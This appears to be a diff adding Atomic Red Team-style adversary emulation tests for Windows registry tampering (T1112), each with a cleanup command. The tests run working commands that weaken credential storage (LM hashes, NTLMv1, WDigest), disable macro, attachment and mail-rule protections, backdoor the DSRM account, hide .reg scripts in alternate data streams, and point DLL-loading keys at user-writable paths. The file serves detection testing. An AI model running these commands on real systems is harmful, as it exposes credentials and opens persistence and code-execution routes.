@@ -1464,3 +1464,530 @@ atomic_tests:
       }
     name: powershell
     elevation_required: true
+- name: Enable WDigest Credential Guard Bypass Flag via Reg.exe
+  description: |
+    Sets the IsCredGuardEnabled value under the WDigest SecurityProviders key. Attackers flip
+    WDigest/CredGuard related flags so that plaintext credentials are cached in memory for later dumping.
+    Upon successful execution, reg.exe prints "The operation completed successfully." and the value is created.
+    References: https://attack.mitre.org/techniques/T1112/ ; https://learn.microsoft.com/windows/security/identity-protection/credential-guard/
+  supported_platforms:
+  - windows
+  executor:
+    command: |
+      reg add "HKLM\SYSTEM\CurrentControlSet\Control\SecurityProviders\WDigest" /v IsCredGuardEnabled /t REG_DWORD /d "0" /f
+    cleanup_command: |
+      reg delete "HKLM\SYSTEM\CurrentControlSet\Control\SecurityProviders\WDigest" /v IsCredGuardEnabled /f >nul 2>&1
+    name: command_prompt
+    elevation_required: true
+- name: NetNTLM Downgrade via LMCompatibilityLevel Registry Key
+  description: |
+    Sets LmCompatibilityLevel to 0 under the LSA key, downgrading the host to send LM and NTLMv1
+    responses that are easier to relay or crack.
+    Upon successful execution reg.exe prints "The operation completed successfully.".
+    References: https://attack.mitre.org/techniques/T1112/ ; https://learn.microsoft.com/windows/security/threat-protection/security-policy-settings/network-security-lan-manager-authentication-level
+  supported_platforms:
+  - windows
+  executor:
+    command: |
+      reg add "HKLM\SYSTEM\CurrentControlSet\Control\Lsa" /v LmCompatibilityLevel /t REG_DWORD /d "0" /f
+    cleanup_command: |
+      reg delete "HKLM\SYSTEM\CurrentControlSet\Control\Lsa" /v LmCompatibilityLevel /f >nul 2>&1
+    name: command_prompt
+    elevation_required: true
+- name: Disable Crash Dump Generation via Registry
+  description: |
+    Sets CrashDumpEnabled to 0 under CrashControl so the system produces no memory dump on a crash,
+    a step some malware takes to hinder forensics. The CrashControl key is exported to %TEMP% first and
+    imported again by the cleanup command.
+    Upon successful execution reg.exe prints "The operation completed successfully.".
+    References: https://attack.mitre.org/techniques/T1112/ ; https://learn.microsoft.com/windows-hardware/drivers/debugger/crash-dump-files
+  supported_platforms:
+  - windows
+  executor:
+    command: |
+      reg export "HKLM\SYSTEM\CurrentControlSet\Control\CrashControl" "%TEMP%\T1112_crashcontrol_backup.reg" /y
+      reg add "HKLM\SYSTEM\CurrentControlSet\Control\CrashControl" /v CrashDumpEnabled /t REG_DWORD /d "0" /f
+    cleanup_command: |
+      reg import "%TEMP%\T1112_crashcontrol_backup.reg" >nul 2>&1
+      del "%TEMP%\T1112_crashcontrol_backup.reg" >nul 2>&1
+    name: command_prompt
+    elevation_required: true
+- name: Enable Multiple Terminal Server Sessions via Winlogon Registry
+  description: |
+    Sets AllowMultipleTSSessions under Winlogon to allow more than one interactive Terminal Server session.
+    Upon successful execution reg.exe prints "The operation completed successfully.".
+    References: https://attack.mitre.org/techniques/T1112/
+  supported_platforms:
+  - windows
+  executor:
+    command: |
+      reg add "HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon" /v AllowMultipleTSSessions /t REG_DWORD /d "1" /f
+    cleanup_command: |
+      reg delete "HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon" /v AllowMultipleTSSessions /f >nul 2>&1
+    name: command_prompt
+    elevation_required: true
+- name: Tamper ClickOnce Trust Prompt Level via Registry
+  description: |
+    Sets the ClickOnce TrustManager PromptingLevel for the Internet zone to Enabled, so ClickOnce
+    applications launch without a trust prompt.
+    Upon successful execution reg.exe prints "The operation completed successfully.".
+    References: https://attack.mitre.org/techniques/T1112/ ; https://learn.microsoft.com/visualstudio/deployment/trustmanager-and-the-internet-zone
+  supported_platforms:
+  - windows
+  executor:
+    command: |
+      reg add "HKCU\SOFTWARE\Microsoft\.NETFramework\Security\TrustManager\PromptingLevel" /v Internet /t REG_SZ /d "Enabled" /f
+    cleanup_command: |
+      reg delete "HKCU\SOFTWARE\Microsoft\.NETFramework\Security\TrustManager\PromptingLevel" /v Internet /f >nul 2>&1
+    name: command_prompt
+- name: Enable Edge Built-in DNS-over-HTTPS Client via Registry
+  description: |
+    Enables Microsoft Edge's built-in DNS-over-HTTPS client via policy, which can be used to hide
+    C2 name resolution from local DNS monitoring.
+    Upon successful execution reg.exe prints "The operation completed successfully.".
+    References: https://attack.mitre.org/techniques/T1112/ ; https://learn.microsoft.com/deployedge/microsoft-edge-policies#builtindnsclientenabled
+  supported_platforms:
+  - windows
+  executor:
+    command: |
+      reg add "HKLM\SOFTWARE\Policies\Microsoft\Edge" /v BuiltInDnsClientEnabled /t REG_DWORD /d "1" /f
+    cleanup_command: |
+      reg delete "HKLM\SOFTWARE\Policies\Microsoft\Edge" /v BuiltInDnsClientEnabled /f >nul 2>&1
+    name: command_prompt
+    elevation_required: true
+- name: Hijack Service Performance Monitoring DLL via Registry
+  description: |
+    Points a service's Performance\Library value at a DLL outside the system directories. The
+    Performance Library DLL is loaded by processes that query the service's performance counters,
+    giving code execution (T1574.011).
+    Upon successful execution reg.exe prints "The operation completed successfully.".
+    References: https://attack.mitre.org/techniques/T1574/011/
+  supported_platforms:
+  - windows
+  executor:
+    command: |
+      reg add "HKLM\SYSTEM\CurrentControlSet\Services\AtomicT1112Svc\Performance" /v Library /t REG_SZ /d "C:\Users\Public\atomic_perf.dll" /f
+    cleanup_command: |
+      reg delete "HKLM\SYSTEM\CurrentControlSet\Services\AtomicT1112Svc" /f >nul 2>&1
+    name: command_prompt
+    elevation_required: true
+- name: Suspicious Desktop Wallpaper Change via Reg.exe
+  description: |
+    Uses reg.exe to lock the desktop wallpaper (NoChangingWallpaper) and point Wallpaper at an attacker
+    image - the registry footprint left by several wallpaper-defacing extortion tools (T1491.001).
+    The desktop settings are exported to %TEMP% first and imported again by the cleanup command.
+    Upon successful execution reg.exe prints "The operation completed successfully." four times.
+    References: https://attack.mitre.org/techniques/T1491/001/
+  supported_platforms:
+  - windows
+  executor:
+    command: |
+      reg export "HKCU\Control Panel\Desktop" "%TEMP%\T1112_desktop_backup.reg" /y
+      reg add "HKCU\Software\Microsoft\Windows\CurrentVersion\Policies\ActiveDesktop" /v NoChangingWallpaper /t REG_DWORD /d 1 /f
+      reg add "HKCU\Control Panel\Desktop" /v Wallpaper /t REG_SZ /d "C:\Users\Public\atomic.jpg" /f
+      reg add "HKCU\Control Panel\Desktop" /v WallpaperStyle /t REG_SZ /d 2 /f
+    cleanup_command: |
+      reg delete "HKCU\Software\Microsoft\Windows\CurrentVersion\Policies\ActiveDesktop" /v NoChangingWallpaper /f >nul 2>&1
+      reg import "%TEMP%\T1112_desktop_backup.reg" >nul 2>&1
+      del "%TEMP%\T1112_desktop_backup.reg" >nul 2>&1
+    name: command_prompt
+    elevation_required: true
+- name: Import Registry Key From File via Reg.exe
+  description: |
+    Writes a .reg file to the temp directory and imports it with reg.exe, a common way to drop
+    registry based configuration or persistence from a staged file.
+    Upon successful execution reg.exe prints "The operation completed successfully.".
+    References: https://attack.mitre.org/techniques/T1112/
+  supported_platforms:
+  - windows
+  executor:
+    command: |
+      (echo Windows Registry Editor Version 5.00& echo.& echo [HKEY_CURRENT_USER\Software\AtomicT1112]& echo "Test"="1")> "%TEMP%\T1112_import.reg"
+      reg import "%TEMP%\T1112_import.reg"
+    cleanup_command: |
+      reg delete "HKCU\Software\AtomicT1112" /f >nul 2>&1
+      del "%TEMP%\T1112_import.reg" >nul 2>&1
+    name: command_prompt
+- name: Silently Import Registry Key via Regedit.exe
+  description: |
+    Imports a staged .reg file silently with "regedit /s", applying registry changes without any UI.
+    Upon successful execution the key is created with no window shown.
+    References: https://attack.mitre.org/techniques/T1112/
+  supported_platforms:
+  - windows
+  executor:
+    command: |
+      (echo Windows Registry Editor Version 5.00& echo.& echo [HKEY_CURRENT_USER\Software\AtomicT1112R]& echo "Test"="1")> "%TEMP%\T1112_regedit.reg"
+      regedit /s "%TEMP%\T1112_regedit.reg"
+    cleanup_command: |
+      reg delete "HKCU\Software\AtomicT1112R" /f >nul 2>&1
+      del "%TEMP%\T1112_regedit.reg" >nul 2>&1
+    name: command_prompt
+    elevation_required: true
+- name: Modify Registry via Regini.exe Script File
+  description: |
+    Uses the built-in regini.exe utility to apply registry changes from a script file - a
+    lesser-known living-off-the-land path for registry modification that can also set key permissions.
+    Upon successful execution regini.exe applies the script with no error.
+    References: https://attack.mitre.org/techniques/T1112/ ; https://lolbas-project.github.io/lolbas/Binaries/Regini/
+  supported_platforms:
+  - windows
+  executor:
+    command: |
+      (echo HKEY_CURRENT_USER\Software\AtomicT1112I& echo     Test = REG_SZ 1)> "%TEMP%\T1112.ini"
+      regini "%TEMP%\T1112.ini"
+    cleanup_command: |
+      reg delete "HKCU\Software\AtomicT1112I" /f >nul 2>&1
+      del "%TEMP%\T1112.ini" >nul 2>&1
+    name: command_prompt
+- name: Import a Registry File from an Alternate Data Stream using Regedit.exe
+  description: |
+    Hides a .reg file in an alternate data stream of a text file and imports it from there with "regedit.exe /s".
+    See https://lolbas-project.github.io/lolbas/Binaries/Regedit/
+    Upon successful execution, the value RegeditAdsImport is created below HKCU\Software\AtomicRedTeam\T1112.
+  supported_platforms:
+  - windows
+  executor:
+    command: |
+      echo T1112 > "C:\Users\Public\T1112_ads_host.txt"
+      (echo Windows Registry Editor Version 5.00& echo.& echo [HKEY_CURRENT_USER\Software\AtomicRedTeam\T1112]& echo "RegeditAdsImport"="1") > "C:\Users\Public\T1112_ads_host.txt:hidden.reg"
+      regedit.exe /s "C:\Users\Public\T1112_ads_host.txt:hidden.reg"
+    cleanup_command: |
+      reg delete "HKCU\Software\AtomicRedTeam\T1112" /v RegeditAdsImport /f >nul 2>&1
+      del /f /q "C:\Users\Public\T1112_ads_host.txt" >nul 2>&1
+    name: command_prompt
+    elevation_required: true
+- name: Modify the Registry from an Alternate Data Stream using Regini.exe
+  description: |
+    Hides a regini script in an alternate data stream of a text file and applies it from there with regini.exe.
+    See https://lolbas-project.github.io/lolbas/Binaries/Regini/
+    Upon successful execution, the value ReginiAdsValue is created below HKCU\Software\AtomicRedTeam\T1112_regini.
+  supported_platforms:
+  - windows
+  executor:
+    command: |
+      echo T1112 > "%TEMP%\T1112_regini_host.txt"
+      (echo HKEY_CURRENT_USER\Software\AtomicRedTeam\T1112_regini& echo     ReginiAdsValue = REG_SZ T1112) > "%TEMP%\T1112_regini_host.txt:hidden.ini"
+      regini.exe "%TEMP%\T1112_regini_host.txt:hidden.ini"
+    cleanup_command: |
+      reg delete "HKCU\Software\AtomicRedTeam\T1112_regini" /f >nul 2>&1
+      del /f /q "%TEMP%\T1112_regini_host.txt" >nul 2>&1
+    name: command_prompt
+- name: Change the WSL InstallLocation Registry Value using Reg.exe
+  description: |
+    Changes the InstallLocation value below HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Lxss\MSI with reg.exe. Windows starts
+    wsl.exe from this folder, so an adversary can redirect the WSL launcher to a folder under their control.
+    The previous value is saved to %TEMP%\T1112_Lxss_InstallLocation.bak and restored by the cleanup command.
+    Upon successful execution, reg.exe reports "The operation completed successfully."
+  supported_platforms:
+  - windows
+  executor:
+    command: |
+      $key = 'HKLM:\SOFTWARE\Microsoft\Windows\CurrentVersion\Lxss\MSI'
+      $old = (Get-ItemProperty -Path $key -Name 'InstallLocation' -ErrorAction SilentlyContinue).'InstallLocation'
+      $state = if ($null -eq $old) { 'absent' } else { "$old" }
+      Set-Content -Path "$env:TEMP\T1112_Lxss_InstallLocation.bak" -Value $state
+      reg.exe add "HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Lxss\MSI" /v InstallLocation /t REG_SZ /d C:\Users\Public\T1112_wsl /f
+    cleanup_command: |
+      $key = 'HKLM:\SOFTWARE\Microsoft\Windows\CurrentVersion\Lxss\MSI'
+      $bak = "$env:TEMP\T1112_Lxss_InstallLocation.bak"
+      if (Test-Path $bak) {
+        $state = (Get-Content $bak -Raw).Trim()
+        if ($state -eq 'absent') { Remove-ItemProperty -Path $key -Name 'InstallLocation' -ErrorAction SilentlyContinue }
+        else { Set-ItemProperty -Path $key -Name 'InstallLocation' -Value $state }
+        Remove-Item $bak -Force
+      }
+    name: powershell
+    elevation_required: true
+- name: Enable LM Hash Storage via NoLMHash using Reg.exe
+  description: |
+    Sets NoLMHash below HKLM\SYSTEM\CurrentControlSet\Control\Lsa to 0 with reg.exe. Windows then stores the weak LAN Manager hash
+    again at the next password change. The previous value is saved to %TEMP%\T1112_NoLMHash.bak and restored by the cleanup command.
+    Upon successful execution, reg.exe reports "The operation completed successfully."
+  supported_platforms:
+  - windows
+  executor:
+    command: |
+      $key = 'HKLM:\SYSTEM\CurrentControlSet\Control\Lsa'
+      $old = (Get-ItemProperty -Path $key -Name 'NoLMHash' -ErrorAction SilentlyContinue).'NoLMHash'
+      $state = if ($null -eq $old) { 'absent' } else { "$old" }
+      Set-Content -Path "$env:TEMP\T1112_NoLMHash.bak" -Value $state
+      reg.exe add "HKLM\System\CurrentControlSet\Control\Lsa" /v NoLMHash /t REG_DWORD /d 0 /f
+    cleanup_command: |
+      $key = 'HKLM:\SYSTEM\CurrentControlSet\Control\Lsa'
+      $bak = "$env:TEMP\T1112_NoLMHash.bak"
+      if (Test-Path $bak) {
+        $state = (Get-Content $bak -Raw).Trim()
+        if ($state -eq 'absent') { Remove-ItemProperty -Path $key -Name 'NoLMHash' -ErrorAction SilentlyContinue }
+        else { Set-ItemProperty -Path $key -Name 'NoLMHash' -Value ([int]$state) }
+        Remove-Item $bak -Force
+      }
+    name: powershell
+    elevation_required: true
+- name: Change the Fax Service Account and Fax Device Provider DLL via Registry
+  description: |
+    Changes the account of the Fax service to LocalSystem and points a Fax device provider to a DLL in a user-writable folder.
+    Both changes are used for persistence and privilege escalation through the Fax service. The test only writes the registry
+    values below keys that it creates itself if the Fax feature is not installed, the DLL does not exist.
+    Upon successful execution, reg.exe reports "The operation completed successfully." twice.
+  supported_platforms:
+  - windows
+  executor:
+    command: |
+      reg add "HKLM\SYSTEM\CurrentControlSet\Services\Fax" /v ObjectName /t REG_SZ /d "LocalSystem" /f
+      reg add "HKLM\SOFTWARE\Microsoft\Fax\Device Providers\{2F0A3E4B-7C1D-4C1D-9E5F-0A1B2C3D4E5F}" /v ImageName /t REG_EXPAND_SZ /d "C:\Users\Public\T1112_faxprovider.dll" /f
+    cleanup_command: |
+      sc query Fax >nul 2>&1 && (reg add "HKLM\SYSTEM\CurrentControlSet\Services\Fax" /v ObjectName /t REG_SZ /d "NT AUTHORITY\NetworkService" /f >nul 2>&1) || (reg delete "HKLM\SYSTEM\CurrentControlSet\Services\Fax" /f >nul 2>&1)
+      reg delete "HKLM\SOFTWARE\Microsoft\Fax\Device Providers\{2F0A3E4B-7C1D-4C1D-9E5F-0A1B2C3D4E5F}" /f >nul 2>&1
+    name: command_prompt
+    elevation_required: true
+- name: Redirect the .NET NGen Assembly Usage Log via Registry
+  description: |
+    Sets NGenAssemblyUsageLog for the current user to a path that does not exist. The .NET runtime then no longer writes its
+    assembly usage logs, which hides the assemblies that were loaded by tools such as execute-assembly.
+    Upon successful execution, reg.exe reports "The operation completed successfully."
+  supported_platforms:
+  - windows
+  executor:
+    command: |
+      reg add "HKCU\Software\Microsoft\.NETFramework" /v NGenAssemblyUsageLog /t REG_SZ /d "zz:\T1112_nonexistent" /f
+    cleanup_command: |
+      reg delete "HKCU\Software\Microsoft\.NETFramework" /v NGenAssemblyUsageLog /f >nul 2>&1
+    name: command_prompt
+- name: Enable Unsafe Client Mail Rules in Outlook via Registry
+  description: |
+    Sets EnableUnsafeClientMailRules to 1 for Outlook 16.0. Outlook rules may then start applications and run macros again,
+    which adversaries use for persistence through malicious mail rules. Office does not have to be installed.
+    Upon successful execution, reg.exe reports "The operation completed successfully."
+  supported_platforms:
+  - windows
+  executor:
+    command: |
+      reg add "HKCU\Software\Microsoft\Office\16.0\Outlook\Security" /v EnableUnsafeClientMailRules /t REG_DWORD /d 1 /f
+    cleanup_command: |
+      reg delete "HKCU\Software\Microsoft\Office\16.0\Outlook\Security" /v EnableUnsafeClientMailRules /f >nul 2>&1
+    name: command_prompt
+- name: Add an Office Trust Record for a Document in the Temp Folder
+  description: |
+    Adds a TrustRecords entry for a Word document in the Temp folder of the current user. Office writes such an entry when a user
+    clicks "Enable Content"; adversaries add it themselves so that macros in a dropped document run without the warning bar.
+    Office does not have to be installed for the registry change.
+    Upon successful execution, reg.exe reports "The operation completed successfully."
+  supported_platforms:
+  - windows
+  executor:
+    command: |
+      reg add "HKCU\Software\Microsoft\Office\16.0\Word\Security\Trusted Documents\TrustRecords" /v "%USERPROFILE%/AppData/Local/Temp/T1112_invoice.docm" /t REG_BINARY /d 00112233445566778899AABBFFFFFF7F /f
+    cleanup_command: |
+      reg delete "HKCU\Software\Microsoft\Office\16.0\Word\Security\Trusted Documents\TrustRecords" /v "%USERPROFILE%/AppData/Local/Temp/T1112_invoice.docm" /f >nul 2>&1
+    name: command_prompt
+- name: Add an Office Trusted Location in the Public Folder via Registry
+  description: |
+    Adds C:\Users\Public as a trusted location for Word 16.0. Documents opened from a trusted location run macros without any
+    warning. Office does not have to be installed for the registry change.
+    Upon successful execution, reg.exe reports "The operation completed successfully."
+  supported_platforms:
+  - windows
+  executor:
+    command: |
+      reg add "HKCU\Software\Microsoft\Office\16.0\Word\Security\Trusted Locations\Location99" /v Path /t REG_SZ /d C:\Users\Public\ /f
+    cleanup_command: |
+      reg delete "HKCU\Software\Microsoft\Office\16.0\Word\Security\Trusted Locations\Location99" /f >nul 2>&1
+    name: command_prompt
+- name: Set an Outlook Today Page URL via Registry
+  description: |
+    Sets a custom URL for the Outlook Today page of Outlook 16.0. Outlook renders this page with its own privileges when the
+    folder is opened, which has been abused for persistence. Office does not have to be installed for the registry change.
+    Upon successful execution, reg.exe reports "The operation completed successfully."
+  supported_platforms:
+  - windows
+  executor:
+    command: |
+      reg add "HKCU\Software\Microsoft\Office\16.0\Outlook\Today" /v UserDefinedUrl /t REG_SZ /d "http://127.0.0.1/T1112_today.html" /f
+    cleanup_command: |
+      reg delete "HKCU\Software\Microsoft\Office\16.0\Outlook\Today" /v UserDefinedUrl /f >nul 2>&1
+    name: command_prompt
+- name: Redirect the MSDTC Oracle OCI Library via Registry
+  description: |
+    Changes the OracleOciLib value of the Distributed Transaction Coordinator (MSDTC). MSDTC loads the DLL named there at start,
+    which allows DLL hijacking with a planted library. The cleanup command sets the Windows default (oci.dll) again.
+    Upon successful execution, reg.exe reports "The operation completed successfully."
+  supported_platforms:
+  - windows
+  executor:
+    command: |
+      reg add "HKLM\SOFTWARE\Microsoft\MSDTC\MTxOCI" /v OracleOciLib /t REG_SZ /d "T1112_atomic.dll" /f
+    cleanup_command: |
+      reg add "HKLM\SOFTWARE\Microsoft\MSDTC\MTxOCI" /v OracleOciLib /t REG_SZ /d oci.dll /f >nul 2>&1
+    name: command_prompt
+    elevation_required: true
+- name: Register a DHCP Server Callout DLL via Registry
+  description: |
+    Writes the CalloutDlls value of the DHCP Server service. A DHCP server loads the listed DLLs at start, which gives code
+    execution as SYSTEM on the server. On systems without the DHCP Server role the key is created by the test, the DLL does not exist.
+    Upon successful execution, reg.exe reports "The operation completed successfully."
+  supported_platforms:
+  - windows
+  executor:
+    command: |
+      reg add "HKLM\SYSTEM\CurrentControlSet\Services\DHCPServer\Parameters" /v CalloutDlls /t REG_MULTI_SZ /d "C:\Users\Public\T1112_callout.dll" /f
+    cleanup_command: |
+      reg delete "HKLM\SYSTEM\CurrentControlSet\Services\DHCPServer\Parameters" /v CalloutDlls /f >nul 2>&1
+    name: command_prompt
+    elevation_required: true
+- name: Register a DNS Server Plugin DLL via Registry
+  description: |
+    Writes the ServerLevelPluginDll value of the DNS Server service, the registry change behind "dnscmd /config /serverlevelplugindll".
+    A DNS server loads this DLL as SYSTEM at start. On systems without the DNS Server role the key is created by the test,
+    the DLL does not exist.
+    Upon successful execution, reg.exe reports "The operation completed successfully."
+  supported_platforms:
+  - windows
+  executor:
+    command: |
+      reg add "HKLM\SYSTEM\CurrentControlSet\Services\DNS\Parameters" /v ServerLevelPluginDll /t REG_SZ /d "C:\Users\Public\T1112_dnsplugin.dll" /f
+    cleanup_command: |
+      reg delete "HKLM\SYSTEM\CurrentControlSet\Services\DNS\Parameters" /v ServerLevelPluginDll /f >nul 2>&1
+    name: command_prompt
+    elevation_required: true
+- name: Weaken the Attachment Manager via Policy Registry Values
+  description: |
+    Changes the Attachment Manager policies of the current user: executable file types are declared low risk and zone information
+    (Mark of the Web) is no longer saved for downloaded files. Files from the internet then open without a security warning.
+    Upon successful execution, reg.exe reports "The operation completed successfully." twice.
+  supported_platforms:
+  - windows
+  executor:
+    command: |
+      reg add "HKCU\Software\Microsoft\Windows\CurrentVersion\Policies\Associations" /v LowRiskFileTypes /t REG_SZ /d ".zip;.rar;.exe;.bat;.cmd;.msi;" /f
+      reg add "HKCU\Software\Microsoft\Windows\CurrentVersion\Policies\Attachments" /v SaveZoneInformation /t REG_DWORD /d 2 /f
+    cleanup_command: |
+      reg delete "HKCU\Software\Microsoft\Windows\CurrentVersion\Policies\Associations" /v LowRiskFileTypes /f >nul 2>&1
+      reg delete "HKCU\Software\Microsoft\Windows\CurrentVersion\Policies\Attachments" /v SaveZoneInformation /f >nul 2>&1
+    name: command_prompt
+    elevation_required: true
+- name: Accept a Sysinternals EULA via Registry without the Sysinternals Tool
+  description: |
+    Sets EulaAccepted for the Sysinternals tool Handle with reg.exe. Adversaries set this value before they start a renamed
+    Sysinternals tool so that no license dialog appears.
+    Upon successful execution, reg.exe reports "The operation completed successfully."
+  supported_platforms:
+  - windows
+  executor:
+    command: |
+      reg add "HKCU\Software\Sysinternals\Handle" /v EulaAccepted /t REG_DWORD /d 1 /f
+    cleanup_command: |
+      reg delete "HKCU\Software\Sysinternals\Handle" /v EulaAccepted /f >nul 2>&1
+    name: command_prompt
+- name: Store a VBScript Payload in the Registry
+  description: |
+    Stores a VBScript one-liner in a registry value below HKCU\Software\Microsoft\Windows\CurrentVersion. Fileless malware keeps its
+    payload in the registry and starts it later with mshta or rundll32. The payload of this test only shows that it would run,
+    nothing executes it.
+    Upon successful execution, reg.exe reports "The operation completed successfully."
+  supported_platforms:
+  - windows
+  executor:
+    command: |
+      reg add "HKCU\Software\Microsoft\Windows\CurrentVersion\Explorer\AtomicRedTeam" /v T1112Payload /t REG_SZ /d "vbscript:CreateObject(\"WScript.Shell\").Popup(\"T1112\")(window.close)" /f
+    cleanup_command: |
+      reg delete "HKCU\Software\Microsoft\Windows\CurrentVersion\Explorer\AtomicRedTeam" /f >nul 2>&1
+    name: command_prompt
+- name: Allow Sideloading of All Trusted Apps via Policy Registry Value
+  description: |
+    Sets the policy AllowAllTrustedApps to 1. Windows then installs signed app packages (MSIX/AppX) from outside the Microsoft Store,
+    which adversaries use to deliver malicious app packages.
+    Upon successful execution, reg.exe reports "The operation completed successfully."
+  supported_platforms:
+  - windows
+  executor:
+    command: |
+      reg add "HKLM\SOFTWARE\Policies\Microsoft\Windows\Appx" /v AllowAllTrustedApps /t REG_DWORD /d 1 /f
+    cleanup_command: |
+      reg delete "HKLM\SOFTWARE\Policies\Microsoft\Windows\Appx" /v AllowAllTrustedApps /f >nul 2>&1
+    name: command_prompt
+    elevation_required: true
+- name: Change the DSRM Administrator Logon Behavior via Registry
+  description: |
+    Sets DsrmAdminLogonBehavior to 2. On a domain controller the Directory Services Restore Mode (DSRM) administrator can then log
+    on over the network at any time, which turns this local account into a backdoor. On other systems the value has no effect.
+    Upon successful execution, reg.exe reports "The operation completed successfully."
+  supported_platforms:
+  - windows
+  executor:
+    command: |
+      reg add "HKLM\SYSTEM\CurrentControlSet\Control\Lsa" /v DsrmAdminLogonBehavior /t REG_DWORD /d 2 /f
+    cleanup_command: |
+      reg delete "HKLM\SYSTEM\CurrentControlSet\Control\Lsa" /v DsrmAdminLogonBehavior /f >nul 2>&1
+    name: command_prompt
+    elevation_required: true
+- name: Register a Keyboard Layout IME File from the Public Folder
+  description: |
+    Creates a keyboard layout entry whose "Ime File" value points to a DLL in C:\Users\Public. Windows loads the IME file into
+    processes that use the layout, which has been abused for persistence and code injection. The layout ID of the test is unused
+    and the DLL does not exist.
+    Upon successful execution, reg.exe reports "The operation completed successfully."
+  supported_platforms:
+  - windows
+  executor:
+    command: |
+      reg add "HKLM\SYSTEM\CurrentControlSet\Control\Keyboard Layouts\E0FE0409" /v "Ime File" /t REG_SZ /d "C:\Users\Public\T1112_ime.dll" /f
+    cleanup_command: |
+      reg delete "HKLM\SYSTEM\CurrentControlSet\Control\Keyboard Layouts\E0FE0409" /f >nul 2>&1
+    name: command_prompt
+    elevation_required: true
+- name: Register an ODBC Driver DLL from ProgramData via Registry
+  description: |
+    Registers an ODBC driver whose Driver value points to a DLL in C:\ProgramData. Applications that use this driver load the DLL,
+    which has been used for persistence on database servers. The DLL of the test does not exist.
+    Upon successful execution, reg.exe reports "The operation completed successfully."
+  supported_platforms:
+  - windows
+  executor:
+    command: |
+      reg add "HKLM\SOFTWARE\ODBC\ODBCINST.INI\AtomicRedTeam T1112 Driver" /v Driver /t REG_SZ /d "C:\ProgramData\T1112_odbc.dll" /f
+    cleanup_command: |
+      reg delete "HKLM\SOFTWARE\ODBC\ODBCINST.INI\AtomicRedTeam T1112 Driver" /f >nul 2>&1
+    name: command_prompt
+    elevation_required: true
+- name: Set an HTML Help Author Helper DLL via Registry
+  description: |
+    Sets the Location value of the HtmlHelp Author key to a DLL in C:\Users\Public. hh.exe loads this DLL when a compiled help
+    file is opened, which can be used for persistence. The DLL of the test does not exist.
+    Upon successful execution, reg.exe reports "The operation completed successfully."
+  supported_platforms:
+  - windows
+  executor:
+    command: |
+      reg add "HKCU\Software\Microsoft\HtmlHelp Author" /v Location /t REG_SZ /d "C:\Users\Public\T1112_hha.dll" /f
+    cleanup_command: |
+      reg delete "HKCU\Software\Microsoft\HtmlHelp Author" /v Location /f >nul 2>&1
+    name: command_prompt
+- name: Set a Stemmer DLL Path Override for the Search Indexer via Registry
+  description: |
+    Sets StemmerDLLPathOverride for a Content Index language. The Windows Search indexer loads the DLL named there, which can be
+    used for persistence. The DLL of the test does not exist.
+    Upon successful execution, reg.exe reports "The operation completed successfully."
+  supported_platforms:
+  - windows
+  executor:
+    command: |
+      reg add "HKLM\SYSTEM\CurrentControlSet\Control\ContentIndex\Language\English_US" /v StemmerDLLPathOverride /t REG_SZ /d "C:\Users\Public\T1112_stemmer.dll" /f
+    cleanup_command: |
+      reg delete "HKLM\SYSTEM\CurrentControlSet\Control\ContentIndex\Language\English_US" /v StemmerDLLPathOverride /f >nul 2>&1
+    name: command_prompt
+    elevation_required: true
+- name: Set a WerFault ReflectDebugger via Registry
+  description: |
+    Sets the ReflectDebugger value of Windows Error Reporting. "WerFault.exe -pr" starts the program named there, which can be used
+    to run a payload under a trusted parent process. The program of the test does not exist.
+    Upon successful execution, reg.exe reports "The operation completed successfully."
+  supported_platforms:
+  - windows
+  executor:
+    command: |
+      reg add "HKLM\SOFTWARE\Microsoft\Windows\Windows Error Reporting\Hangs" /v ReflectDebugger /t REG_SZ /d "C:\Users\Public\T1112_reflect.exe" /f
+    cleanup_command: |
+      reg delete "HKLM\SOFTWARE\Microsoft\Windows\Windows Error Reporting\Hangs" /v ReflectDebugger /f >nul 2>&1
+    name: command_prompt
+    elevation_required: true
